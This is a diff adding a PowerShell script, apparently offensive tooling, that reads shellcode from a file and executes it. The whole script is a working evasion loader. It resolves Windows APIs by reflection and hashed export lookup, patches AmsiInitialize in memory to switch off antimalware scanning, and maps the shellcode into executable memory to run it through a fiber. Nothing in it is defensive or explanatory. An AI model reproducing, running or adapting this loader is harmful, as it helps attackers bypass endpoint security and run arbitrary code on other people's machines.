@@ -1,0 +1,160 @@
+param([string]$BinPath)
+
+$shellcode = [IO.File]::ReadAllBytes($BinPath)
+
+# ================================================================
+# Reflection plumbing — PS 5.1 / .NET Framework 4
+# ================================================================
+function New-DelegateType {
+    param([Type]$ret, [Type[]]$params)
+    $an  = New-Object System.Reflection.AssemblyName
+    $an.Name = "a$([guid]::NewGuid().ToString('N').Substring(0,8))"
+    $ab  = [System.AppDomain]::CurrentDomain.DefineDynamicAssembly($an, [Reflection.Emit.AssemblyBuilderAccess]::Run)
+    $tb  = $ab.DefineDynamicModule("m").DefineType(
+               "D$([guid]::NewGuid().ToString('N').Substring(0,8))",
+               "Class,Public,Sealed,AnsiClass,AutoClass",
+               [System.MulticastDelegate])
+    $c   = $tb.DefineConstructor("RTSpecialName,HideBySig,Public",
+               [Reflection.CallingConventions]::Standard,
+               @([object],[IntPtr]))
+    $c.SetImplementationFlags("Runtime,Managed")
+    $inv = $tb.DefineMethod("Invoke","Public,HideBySig,NewSlot,Virtual",$ret,$params)
+    $inv.SetImplementationFlags("Runtime,Managed")
+    return $tb.CreateType()
+}
+
+function New-Delegate {
+    param([IntPtr]$addr, [Type]$dt)
+    $m = [System.Runtime.InteropServices.Marshal].GetMethod(
+        "GetDelegateForFunctionPointer",
+        [Reflection.BindingFlags]"Public,Static", $null,
+        @([IntPtr],[Type]), $null)
+    return $m.MakeGenericMethod($dt).Invoke($null, @($addr, $dt))
+}
+
+# UnsafeNativeMethods approach for PS 5.1
+$script:_ut  = [System.Type]::GetType("Microsoft.Win32.UnsafeNativeMethods,System,Version=4.0.0.0,Culture=neutral,PublicKeyToken=b77a5c561934e089")
+$script:_gmh = $script:_ut.GetMethod("GetModuleHandle")
+$script:_gpa = $script:_ut.GetMethod("GetProcAddress", [Type[]]@([System.Runtime.InteropServices.HandleRef],[string]))
+
+function Get-ModuleBase {
+    param([string]$dll)
+    $h = $script:_gmh.Invoke($null, @($dll))
+    if ($h -ne [IntPtr]::Zero) { return $h }
+    # Not loaded yet — force load via LoadLibraryA from kernel32
+    $k32  = $script:_gmh.Invoke($null, @("kernel32.dll"))
+    $href = New-Object System.Runtime.InteropServices.HandleRef($null, $k32)
+    $llA  = $script:_gpa.Invoke($null, @($href, "LoadLibraryA"))
+    $llT  = New-DelegateType ([IntPtr]) @([string])
+    $LL   = New-Delegate $llA $llT
+    return $LL.Invoke($dll)
+}
+
+function Get-ProcAddr {
+    param([string]$dll, [string]$func)
+    $hMod = Get-ModuleBase $dll
+    $href = New-Object System.Runtime.InteropServices.HandleRef($null, $hMod)
+    return $script:_gpa.Invoke($null, @($href, $func))
+}
+
+function Get-ProcByHash {
+    param([string]$dll, [uint32]$targetHash)
+    $M    = [System.Runtime.InteropServices.Marshal]
+    $base = Get-ModuleBase $dll
+
+    # Parse PE export directory
+    # e_lfanew at 0x3C
+    $e_lfanew = $M::ReadInt32([IntPtr]($base.ToInt64() + 0x3C))
+    # IMAGE_NT_HEADERS: Signature(4) + FileHeader(20) + OptionalHeader
+    # OptionalHeader starts at e_lfanew+4+20 = e_lfanew+24
+    # Magic at OptionalHeader+0: 0x10B=PE32, 0x20B=PE32+
+    $magic = $M::ReadInt16([IntPtr]($base.ToInt64() + $e_lfanew + 24))
+    if ($magic -eq 0x20B) {
+        # PE32+ (64-bit): DataDirectory[0] (Export) at OptionalHeader+112
+        $exportRVA = $M::ReadInt32([IntPtr]($base.ToInt64() + $e_lfanew + 24 + 112))
+    } else {
+        # PE32 (32-bit): DataDirectory[0] at OptionalHeader+96
+        $exportRVA = $M::ReadInt32([IntPtr]($base.ToInt64() + $e_lfanew + 24 + 96))
+    }
+
+    $eDir = [IntPtr]($base.ToInt64() + $exportRVA)
+    $nNum = $M::ReadInt32([IntPtr]($eDir.ToInt64() + 0x18))   # NumberOfNames
+    $nRVA = $M::ReadInt32([IntPtr]($eDir.ToInt64() + 0x20))   # AddressOfNames
+    $oRVA = $M::ReadInt32([IntPtr]($eDir.ToInt64() + 0x24))   # AddressOfNameOrdinals
+    $fRVA = $M::ReadInt32([IntPtr]($eDir.ToInt64() + 0x1C))   # AddressOfFunctions
+
+    for ($i = 0; $i -lt $nNum; $i++) {
+        $pnRVA = $M::ReadInt32([IntPtr]($base.ToInt64() + $nRVA + $i * 4))
+        $name  = $M::PtrToStringAnsi([IntPtr]($base.ToInt64() + $pnRVA))
+        $h     = [uint32]5381
+        foreach ($ch in $name.ToCharArray()) { $h = (($h -shl 5) + $h) + [uint32][int]$ch }
+        if ($h -eq $targetHash) {
+            $ord   = [uint32]$M::ReadInt16([IntPtr]($base.ToInt64() + $oRVA + $i * 2))
+            $pfRVA = $M::ReadInt32([IntPtr]($base.ToInt64() + $fRVA + $ord * 4))
+            return [IntPtr]($base.ToInt64() + $pfRVA)
+        }
+    }
+    return [IntPtr]::Zero
+}
+
+# ================================================================
+# AMSI patch — xor eax,eax; ret
+# ================================================================
+$amsiAddr = Get-ProcAddr "amsi.dll" "AmsiInitialize"
+if ($amsiAddr -eq [IntPtr]::Zero) {
+    Write-Host "[-] AmsiInitialize not found — AMSI patch skipped"
+} else {
+    $vpPtr  = Get-ProcByHash "kernel32.dll" ([uint32]0xC38B1D33)
+    $vpType = New-DelegateType ([bool]) @([IntPtr],[UIntPtr],[UInt32],[UInt32].MakeByRefType())
+    $VP     = New-Delegate $vpPtr $vpType
+    $old    = [UInt32]0
+    $VP.Invoke($amsiAddr, [UIntPtr]3, [UInt32]0x40, [ref]$old) | Out-Null
+    [System.Runtime.InteropServices.Marshal]::Copy([byte[]]@(0x31,0xC0,0xC3), 0, $amsiAddr, 3)
+    $VP.Invoke($amsiAddr, [UIntPtr]3, $old, [ref]$old) | Out-Null
+    Write-Host "[+] AMSI patched"
+}
+
+# ================================================================
+# Fiber + MapViewOfFile
+# ================================================================
+
+# Hashes — verify these match your kernel32 with Get-DJB2 if needed
+$h_VP  = [uint32]0xC38B1D33   # VirtualProtect
+$h_CFM = [uint32]0x9A65CB61   # CreateFileMappingA
+$h_MVF = [uint32]0xDF4D9B1F   # MapViewOfFile
+$h_CTF = [uint32]0x44BEB3A6   # ConvertThreadToFiber
+$h_CF  = [uint32]0x2B1E9AC4   # CreateFiber
+$h_STF = [uint32]0xC0E6F755   # SwitchToFiber
+
+# Resolve and validate each — bail early with useful message if any miss
+$pCFM = Get-ProcByHash "kernel32.dll" $h_CFM; if ($pCFM -eq [IntPtr]::Zero) { Write-Host "[-] CreateFileMappingA not resolved"; exit }
+$pMVF = Get-ProcByHash "kernel32.dll" $h_MVF; if ($pMVF -eq [IntPtr]::Zero) { Write-Host "[-] MapViewOfFile not resolved"; exit }
+$pCTF = Get-ProcByHash "kernel32.dll" $h_CTF; if ($pCTF -eq [IntPtr]::Zero) { Write-Host "[-] ConvertThreadToFiber not resolved"; exit }
+$pCRF = Get-ProcByHash "kernel32.dll" $h_CF;  if ($pCRF -eq [IntPtr]::Zero) { Write-Host "[-] CreateFiber not resolved"; exit }
+$pSTF = Get-ProcByHash "kernel32.dll" $h_STF; if ($pSTF -eq [IntPtr]::Zero) { Write-Host "[-] SwitchToFiber not resolved"; exit }
+
+Write-Host "[+] All APIs resolved"
+
+$CFM = New-Delegate $pCFM (New-DelegateType ([IntPtr]) @([IntPtr],[UInt32],[UInt32],[UInt32],[UInt32],[UInt32]))
+$MVF = New-Delegate $pMVF (New-DelegateType ([IntPtr]) @([IntPtr],[UInt32],[UInt32],[UInt32],[UInt32]))
+$CTF = New-Delegate $pCTF (New-DelegateType ([IntPtr]) @([IntPtr]))
+$CRF = New-Delegate $pCRF (New-DelegateType ([IntPtr]) @([UIntPtr],[IntPtr],[IntPtr]))
+$STF = New-Delegate $pSTF (New-DelegateType ([void])   @([IntPtr]))
+
+$sz   = [UInt32]$shellcode.Length
+$hMap = $CFM.Invoke([IntPtr](-1), [UInt32]0, [UInt32]0x40, [UInt32]0, $sz, [UInt32]0)
+if ($hMap -eq [IntPtr]::Zero) { Write-Host "[-] CreateFileMapping failed"; exit }
+
+$rw = $MVF.Invoke($hMap, [UInt32]0x0002, [UInt32]0, [UInt32]0, $sz)
+if ($rw -eq [IntPtr]::Zero) { Write-Host "[-] MapViewOfFile RW failed"; exit }
+
+[System.Runtime.InteropServices.Marshal]::Copy($shellcode, 0, $rw, $shellcode.Length)
+
+$rx = $MVF.Invoke($hMap, [UInt32]0x0020, [UInt32]0, [UInt32]0, $sz)
+if ($rx -eq [IntPtr]::Zero) { Write-Host "[-] MapViewOfFile RX failed"; exit }
+
+Write-Host "[+] Shellcode mapped — switching to fiber"
+
+$mf = $CTF.Invoke([IntPtr]::Zero)
+$sf = $CRF.Invoke([UIntPtr]0x10000, $rx, [IntPtr]::Zero)
+$STF.Invoke($sf)
